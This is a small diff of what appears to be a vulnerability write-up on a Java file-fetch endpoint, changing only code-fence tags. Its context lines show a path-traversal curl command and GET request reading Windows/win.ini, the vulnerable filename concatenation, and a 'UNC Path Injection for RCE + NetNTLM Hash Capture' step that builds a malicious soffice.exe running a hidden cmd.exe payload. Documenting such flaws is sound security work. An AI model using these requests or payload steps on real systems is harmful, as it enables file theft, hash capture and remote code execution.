@@ -42,7 +42,7 @@ curl -si "http://target.example.com:8080/api/../fetch?filename=../../../../../Wi
 
 Handler (`FetchTmp.doGet()`) concatenates:
 
-```
+```text
 filename = System.getProperty("java.io.tmpdir") + "/" + filename
 ```
 
@@ -92,7 +92,7 @@ GET /api/../fetch?filename=../../../../../Windows/win.ini HTTP/1.1
 
 ## Variant 3: UNC Path Injection for RCE + NetNTLM Hash Capture
 
-```
+```bash
 Step 1: Compile malicious soffice.exe (Windows PE):
         void main() { WinExec("cmd.exe /C <payload>", SW_HIDE); }
 
